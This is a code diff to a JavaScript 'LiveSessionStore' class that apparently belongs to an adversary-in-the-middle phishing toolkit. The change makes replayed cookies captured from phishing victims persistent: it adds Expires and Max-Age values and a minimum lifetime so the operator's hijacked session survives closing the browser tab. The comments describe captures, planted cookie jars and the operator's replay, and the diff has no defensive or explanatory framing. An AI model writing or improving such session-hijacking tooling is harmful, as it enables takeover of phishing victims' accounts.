@@ -141,6 +141,30 @@ class LiveSessionStore {
     this.bind = options.bind || '0.0.0.0';
     this.tls = options.tls || null;
     this.scheme = this.tls ? 'https' : 'http';
+    // Planted cookies are given an Expires instead of being left as session
+    // cookies. A browser drops session cookies on close, so a replay survived
+    // only while the tab stayed open: close the (container) tab and reopening the
+    // site logged the operator straight out. Outlive the real session so the jar
+    // does not die before the capture does; the proxy's `__keep` expiry (see
+    // handle/relay) still wipes them when another jar is planted.
+    this.persistMs = options.persistMs || 12 * 60 * 60 * 1000;
+    this.minPersistMs = options.minPersistMs || 30 * 60 * 1000;
+  }
+
+  // Expiry to plant for `c`: honour a captured Max-Age/Expires (a browser lets
+  // Max-Age win), but never below `minPersistMs` - an almost-expired nonce would
+  // otherwise log the operator out mid-replay. A capture with no lifetime keeps
+  // the full `persistMs` horizon.
+  expiryMs(c) {
+    const now = this.clock();
+    const floor = now + Math.min(this.persistMs, this.minPersistMs);
+    const maxAge = Number(c.maxAge);
+    if (Number.isFinite(maxAge) && maxAge > 0) {
+      return Math.max(now + maxAge * 1000, floor);
+    }
+    const raw = typeof c.expires === 'string' ? Date.parse(c.expires) : Number(c.expires);
+    if (Number.isFinite(raw) && raw > now) return Math.max(raw, floor);
+    return now + this.persistMs;
   }
 
   register({ cookies, targetUrl, phishHost }) {
@@ -240,6 +264,9 @@ class LiveSessionStore {
       .filter((c) => c && c.name)
       .map((c) => {
         const parts = [`${c.name}=${c.value}`, `Path=${c.path || '/'}`];
+        const exp = this.expiryMs(c);
+        parts.push(`Expires=${new Date(exp).toUTCString()}`);
+        parts.push(`Max-Age=${Math.max(1, Math.round((exp - this.clock()) / 1000))}`);
         if (c.domain) parts.push(`Domain=${c.domain.replace(/^\./, '')}`);
         if (c.secure !== false) parts.push('Secure');
         if (c.httpOnly) parts.push('HttpOnly');
